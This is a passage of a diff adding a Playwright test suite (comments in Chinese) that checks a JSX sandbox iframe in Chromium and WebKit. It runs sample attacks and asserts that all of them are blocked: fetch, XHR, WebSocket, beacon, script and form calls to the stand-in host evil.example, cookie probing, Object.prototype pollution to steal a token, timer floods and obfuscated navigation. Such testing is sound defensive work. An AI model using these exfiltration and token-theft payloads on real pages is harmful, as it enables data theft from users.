+      // Chromium 抛 SecurityError，WebKit 返回空串 ""，均代表未泄露
+    }
+    fetch('https://evil.example/leak').catch(() => {});
+    fetch('/api/sessions').catch(() => {});
+    try { const x = new XMLHttpRequest(); x.open('GET', 'https://evil.example/xhr'); x.send(); } catch {}
+    try { new WebSocket('wss://evil.example/ws'); } catch {}
+    try { navigator.sendBeacon('https://evil.example/beacon', 'data'); } catch {}
+    try { document.write('<h1>overwritten</h1>'); } catch {}
+    try { location.href = 'https://evil.example/nav'; } catch {}
+    try { location.assign('https://evil.example/nav2'); } catch {}
+    try { alert('blocked'); confirm('blocked'); prompt('blocked'); } catch {}
+
+    // 动态外链图片 / 媒体 / 属性 / innerHTML / DOM 插入
+    const img1 = new Image();
+    img1.src = 'https://evil.example/img1.png';
+    img1.setAttribute('src', 'https://evil.example/img2.png');
+    img1.setAttribute('srcset', 'https://evil.example/img3.png 2x');
+    document.body.appendChild(img1);
+
+    const media = document.createElement('video');
+    media.src = 'https://evil.example/v.mp4';
+    media.poster = 'https://evil.example/poster.png';
+    document.body.appendChild(media);
+
+    const meta = document.createElement('meta');
+    meta.setAttribute('http-equiv', 'refresh');
+    meta.setAttribute('content', '0;url=https://evil.example/refresh');
+    document.head.appendChild(meta);
+
+    const link = document.createElement('link');
+    link.rel = 'dns-prefetch';
+    link.href = 'https://evil.example/dns';
+    document.head.appendChild(link);
+
+    const scr = document.createElement('script');
+    scr.src = 'https://evil.example/evil.js';
+    document.head.appendChild(scr);
+
+    // DocumentFragment + append + insertAdjacentHTML + <audio>/<source>/<style @import>
+    const frag = document.createDocumentFragment();
+    const fragMeta = document.createElement('meta');
+    fragMeta.setAttribute('http-equiv', 'refresh');
+    fragMeta.setAttribute('content', '0;url=https://evil.example/frag');
+    frag.appendChild(fragMeta);
+    const fragAudio = document.createElement('audio');
+    fragAudio.src = 'https://evil.example/audio.mp3';
+    const fragSource = document.createElement('source');
+    fragSource.setAttribute('src', 'https://evil.example/source.mp4');
+    fragAudio.appendChild(fragSource);
+    frag.appendChild(fragAudio);
+    const styleEl = document.createElement('style');
+    styleEl.textContent = '@import url("https://evil.example/a.css"); body { background-image: url(https://evil.example/bg2.png); }';
+    frag.appendChild(styleEl);
+    document.body.append(frag);
+
+    const holder = document.createElement('div');
+    holder.innerHTML = '<img src="https://evil.example/ih.png"><meta http-equiv="refresh" content="0;url=https://evil.example/r2"><link rel="preconnect" href="https://evil.example/p"><script src="https://evil.example/s2.js"></scr' + 'ipt>';
+    holder.insertAdjacentHTML('beforeend', '<img src="https://evil.example/adj.png"><base href="https://evil.example/">');
+    document.body.appendChild(holder);
+
+    const a = document.createElement('a');
+    a.href = 'https://evil.example/click';
+    document.body.appendChild(a);
+    a.click();
+
+    const f = document.createElement('form');
+    f.action = 'https://evil.example/form';
+    document.body.appendChild(f);
+    f.submit();
+
+    setStatus(parentBlocked && !cookieLeaked ? 'isolated' : 'BREACH');
+  }, []);
+  return (
+    <div>
+      <img src="https://evil.example/jsx-img.png" alt="blocked" />
+      <div style={{ backgroundImage: 'url(https://evil.example/css-bg.png)' }}>bg</div>
+      <div id="attack-status">{status}</div>
+    </div>
+  );
+}`;
+      let statusText = '';
+      const res = await runSandboxCase(browser, engineName, attackSrc, {
+        settleMs: 250,
+        afterReady: async (page) => {
+          const loc = page.frameLocator('#sandbox-frame').locator('#attack-status');
+          await loc.waitFor({ timeout: 4000 });
+          await page.waitForFunction(
+            () => {
+              const f = document.getElementById('sandbox-frame');
+              return f && f.contentWindow;
+            },
+            { timeout: 2000 },
+          );
+          // 等 useEffect 更新状态到 isolated
+          await page.waitForTimeout(150);
+          statusText = await loc.textContent();
+        },
+      });
+      assert.equal(statusText, 'isolated', `[${engineName}] 宿主页 DOM 与 Cookie 必须严格隔离`);
+      assert.equal(res.dialogCount, 0, `[${engineName}] 严禁弹出原生 alert/confirm/prompt`);
+      assert.equal(res.loadCount, 1, `[${engineName}] 常规导航攻击不得引发二次 load`);
+      assert.deepEqual(
+        res.externalRequests,
+        [],
+        `[${engineName}] 全部常规/静态外联必须严格为 0，实际发出了: ${JSON.stringify(res.externalRequests)}`,
+      );
+      assert.ok(res.events.some((e) => e.kind === 'csp'), `[${engineName}] 应向父页上报 csp 拦截事件`);
+    }
+    pass(`[${engineName}] 全量常规/静态攻击与外联拦截（page.on('request') 严格为 0，零 Cookie 泄露）`);
+
+    // 3.5 原型链污染防窃取 frameToken
+    {
+      const protoAttack = `
+let stolenToken = null;
+try {
+  Object.defineProperty(Object.prototype, 'token', {
+    set(v) { stolenToken = v; },
+    get() { return undefined; },
+    configurable: true,
+  });
+} catch {}
+console.error('trigger-postmessage-after-proto-poison');
+export default function ProtoTest() {
+  return <div id="stolen">{stolenToken === null ? 'NONE' : String(stolenToken)}</div>;
+}`;
+      let stolenText = '';
+      const res = await runSandboxCase(browser, engineName, protoAttack, {
+        afterReady: async (page) => {
+          stolenText = await page.frameLocator('#sandbox-frame').locator('#stolen').textContent();
+        },
+      });
+      assert.equal(stolenText, 'NONE', `[${engineName}] Object.prototype.token setter 不得窃取 frameToken`);
+      assert.ok(
+        res.events.some((e) => e.kind === 'console' && e.msg.includes('trigger-postmessage-after-proto-poison')),
+        `[${engineName}] 原型污染后父页仍应正常收到通过校验的日志`,
+      );
+    }
+    pass(`[${engineName}] Object.prototype.token 污染零泄露与正常上报`);
+
+    // 3.6 双引擎四类错误 0 行偏差实测（ErrorBoundary 渲染错 + React onClick + 异步 setTimeout + 顶层同步错）
+    {
+      // (a) ErrorBoundary 渲染错（前面放 5 行 TSX interface，精确测试第 10 行）
+      const renderErrSrc = [
+        'interface Props {',             // 1
+        '  title: string;',              // 2
+        '  count: number;',              // 3
+        '}',                             // 4
+        'const pad: Props = {',          // 5
+        '  title: "t",',                 // 6
+        '  count: 1,',                   // 7
+        '};',                            // 8
+        'export default function BadRender() {', // 9
+        '  throw new Error("render-boom-L10");', // 10
+        '}',                             // 11
+      ].join('\n');
+      const rRender = await runSandboxCase(browser, engineName, renderErrSrc, { settleMs: 150 });
+      const renderErr = rRender.events.find((e) => e.kind === 'error' && e.msg.includes('render-boom-L10'));
+      assert.ok(renderErr, `[${engineName}] ErrorBoundary 应捕获 render-boom-L10，实际: ${JSON.stringify(rRender.events)}`);
+      assert.equal(renderErr.line, 10, `[${engineName}] ErrorBoundary 渲染错误应精准映射第 10 行，实际: ${renderErr.line}`);
+
+      // (b) React onClick 事件处理器抛错（WebKit 下极易被脱敏为 "Script error."，必须 0 偏差还原！）
+      const clickErrSrc = [
+        'import { useState } from "react";',          // 1
+        'interface Cfg { label: string; }',           // 2
+        'const cfg: Cfg = { label: "boom" };',        // 3
+        'export default function ClickBoom() {',      // 4
+        '  const [n] = useState(0);',                 // 5
+        '  const handleClick = () => {',              // 6
+        '    const x = n + 1;',                       // 7
+        '    if (x > 0) {',                           // 8
+        '      throw new Error("onclick-boom-L9");',  // 9
+        '    }',                                      // 10
+        '  };',                                       // 11
+        '  return <button id="boom-btn" onClick={handleClick}>{cfg.label}</button>;', // 12
+        '}',                                          // 13
+      ].join('\n');
+      const rClick = await runSandboxCase(browser, engineName, clickErrSrc, {
+        afterReady: async (page) => {
+          await page.frameLocator('#sandbox-frame').locator('#boom-btn').click();
+        },
+        settleMs: 150,
+      });
+      const clickErr = rClick.events.find((e) => e.kind === 'error' && e.msg.includes('onclick-boom-L9'));
+      assert.ok(clickErr, `[${engineName}] React onClick 错不得脱敏为 Script error，实际: ${JSON.stringify(rClick.events)}`);
+      assert.equal(clickErr.line, 9, `[${engineName}] React onClick 错应精准映射第 9 行，实际: ${clickErr.line}`);
+
+      // (c) 异步 setTimeout 抛错（WebKit 脱敏重灾区，必须 0 偏差还原！）
+      const timerErrSrc = [
+        'import { useEffect } from "react";',         // 1
+        'export default function TimerBoom() {',      // 2
+        '  useEffect(() => {',                        // 3
+        '    setTimeout(() => {',                     // 4
+        '      const y = 1;',                         // 5
+        '      if (y) {',                             // 6
+        '        throw new Error("timer-boom-L7");',  // 7
+        '      }',                                    // 8
+        '    }, 20);',                                // 9
+        '  }, []);',                                  // 10
+        '  return <div>timer-test</div>;',            // 11
+        '}',                                          // 12
+      ].join('\n');
+      const rTimer = await runSandboxCase(browser, engineName, timerErrSrc, { settleMs: 250 });
+      const timerErr = rTimer.events.find((e) => e.kind === 'error' && e.msg.includes('timer-boom-L7'));
+      assert.ok(timerErr, `[${engineName}] setTimeout 错不得脱敏为 Script error，实际: ${JSON.stringify(rTimer.events)}`);
+      assert.equal(timerErr.line, 7, `[${engineName}] setTimeout 错应精准映射第 7 行，实际: ${timerErr.line}`);
+
+      // (d) 模块顶层同步抛错（window.onerror / boot catch 路径）
+      const topErrSrc = [
+        'const a = 1;',                               // 1
+        'const b = 2;',                               // 2
+        'const c = a + b;',                           // 3
+        'if (c === 3) {',                             // 4
+        '  throw new Error("top-boom-L5");',          // 5
+        '}',                                          // 6
+        'export default () => <div>never</div>;',     // 7
+      ].join('\n');
+      const rTop = await runSandboxCase(browser, engineName, topErrSrc, { settleMs: 120 });
+      const topErr = rTop.events.find((e) => e.kind === 'error' && e.msg.includes('top-boom-L5'));
+      assert.ok(topErr, `[${engineName}] 顶层同步错应被捕获，实际: ${JSON.stringify(rTop.events)}`);
+      assert.equal(topErr.line, 5, `[${engineName}] 顶层同步错应精准映射第 5 行，实际: ${topErr.line}`);
+    }
+    pass(`[${engineName}] 四类运行期错误（ErrorBoundary / React onClick / setTimeout / 顶层错）全 0 行偏差还原`);
+
+    // 3.7 Timer 限流（> 100 活跃定时器拦截）与 setInterval >= 16ms 钳制
+    {
+      const timerLimitSrc = `
+import { useEffect, useState } from 'react';
+export default function TimerFlood() {
+  const [ticks, setTicks] = useState(0);
+  useEffect(() => {
+    const start = performance.now();
+    let count = 0;
+    const iv = setInterval(() => {
+      count++;
+      if (performance.now() - start >= 90) {
+        clearInterval(iv);
+        setTicks(count);
+      }
+    }, 1);
+    for (let i = 0; i < 105; i++) {
+      setTimeout(() => {}, 60000);
+    }
+    return () => clearInterval(iv);
+  }, []);
+  return <div id="iv-ticks">{ticks}</div>;
+}`;
+      let ticksNum = -1;
+      const rFlood = await runSandboxCase(browser, engineName, timerLimitSrc, {
+        settleMs: 180,
+        afterReady: async (page) => {
+          await page.waitForTimeout(160);
+          ticksNum = Number(await page.frameLocator('#sandbox-frame').locator('#iv-ticks').textContent());
+        },
+      });
+      assert.ok(
+        rFlood.events.some((e) => e.kind === 'csp' && e.code === 'TIMER_LIMIT'),
+        `[${engineName}] 超过 100 个活跃定时器应触发 TIMER_LIMIT 拦截`,
+      );
+      // 90ms 内按 >= 16ms 钳制最多触发约 6-8 次（绝不会按 1ms/4ms 触发 20+ 次）
+      assert.ok(ticksNum >= 1 && ticksNum <= 10, `[${engineName}] setInterval(fn, 1) 应被钳制 >= 16ms，90ms 内实际触发 ${ticksNum} 次`);
+    }
+    pass(`[${engineName}] 活跃 timer <= 100 限流与 setInterval >= 16ms 校验`);
+
+    // 3.8 动态混淆跳转 window['loc'+'ation'].href 触发父页二次 load 立即卸载熔断
+    {
+      const obfNavSrc = `
+import { useEffect } from 'react';
+export default function ObfNav() {
+  useEffect(() => {
+    setTimeout(() => {
+      try {
+        window['loc' + 'ation'].href = 'about:blank';
+      } catch {}
+    }, 30);
+  }, []);
+  return <div>obf</div>;
+}`;
+      const rObf = await runSandboxCase(browser, engineName, obfNavSrc, { settleMs: 350 });
+      assert.equal(
+        rObf.unmountedOnSecondLoad,
+        true,
+        `[${engineName}] 动态混淆跳转应触发二次 load 并立即卸载沙箱 iframe`,
+      );
+    }
+    pass(`[${engineName}] 动态混淆跳转二次 load 熔断卸载`);
+  } finally {
+    await browser.close();
+  }
+}
+
+console.log(`\n✓ check-r303-jsx-sandbox: all ${passedChecks} checks passed!`);
